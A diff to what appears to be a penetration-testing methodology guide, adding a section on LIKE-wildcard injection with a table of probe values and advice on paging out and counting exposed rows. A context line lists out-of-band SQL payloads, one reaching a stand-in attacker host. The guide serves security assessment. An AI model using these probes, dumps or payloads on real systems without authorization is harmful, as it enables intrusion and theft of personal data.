@@ -44,6 +44,27 @@ diff <(wc -c </tmp/a) <(wc -c </tmp/c)   # error page = size jump
 - **UNION**: only after you know the column count (`ORDER BY n` until it errors, or `UNION SELECT 1,2,3` widening).
 - **OOB**: `LOAD_FILE('\\\\attacker\\x')` (MySQL/Windows), `UTL_HTTP` (Oracle), `xp_dirtree` (MSSQL). Use when blind and time-based is blocked.
 
+### Phase 2b: LIKE-wildcard injection — a separate class, not SQLi
+
+A lookup parameter interpolated into `LIKE '%'||input||'%'` without escaping `%` and `_` is **not** SQL injection. A quote returns 0 rows (the query is parameterized); `%` returns the whole table. Classify it as its own defect — reporting it as SQLi is a wrong-class finding, and skipping it because the quote test was clean is a missed critical.
+
+Run this ladder on every string lookup parameter (`phoneNumber`, `email`, `username`, `invoice`, `code`, `search`, `q`, `filter`):
+
+| Probe | Value | Reading |
+|---|---|---|
+| Baseline | one real value | row count N |
+| Match-all | `%` | count jumps to the table total → wildcard honored |
+| Single-char | `_` | count grows by the wildcard's reach → `_` honored |
+| Prefix ladder | 9/8/7/6-digit prefixes of a real value | all 0 → exact match, no substring; nonzero → substring match |
+| Quote | `'` and `''` | identical to baseline → parameterized, not SQLi |
+| Array | `param[]=x` | 400 → parameter-bound (framework rejects the shape) |
+| Duplicate | `param=a&param=b` | 500 → crash on duplicate key, another signal the value reaches the query raw |
+| Pagination | `page=50000&limit=10` | 200 with rows → no page cap, full dump reachable |
+
+Measure the dump: `meta.totalItems` / `pagination.totalRows` at `%` is the denominator. Then page it out and count what actually came back — "926,067 rows advertised, 4,000 sampled over 40 requests, 3,910 unmasked" is the finding; "the parameter looks injectable" is not.
+
+Escape check: if `\%` returns 0 rows while `%` returns everything, the app escapes nothing and the DB treats the backslash literally — the injection is confirmed at the DB layer, not just the app layer.
+
 ## Phase 3: fingerprint the DBMS
 
 The error text or the working syntax tells you. Do not guess:
@@ -100,6 +121,7 @@ Manual UNION extraction when sqlmap is blocked: `UNION SELECT 1,group_concat(tab
 - [ ] The injection point is stated as method + path + parameter + payload
 - [ ] The impact is measured (rows returned, files read, commands run), not asserted
 - [ ] A negative result names the technique classes tried and the filter that stopped each
+- [ ] LIKE-wildcard ladder run on every string lookup param, and the class named correctly (wildcard ≠ SQLi)
 
 ## Worker checklist
 
